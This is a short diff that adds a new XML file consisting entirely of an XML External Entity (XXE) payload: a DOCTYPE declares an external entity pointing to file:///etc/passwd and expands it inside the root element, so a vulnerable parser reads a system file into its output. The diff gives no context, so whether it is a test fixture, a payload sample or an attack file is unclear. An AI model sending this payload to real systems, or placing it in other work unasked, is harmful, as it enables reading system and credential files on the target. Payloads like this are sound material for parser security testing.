@@ -1,0 +1,5 @@
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY local-file SYSTEM "file:///etc/passwd">
+]>
+<root>&local-file;</root>
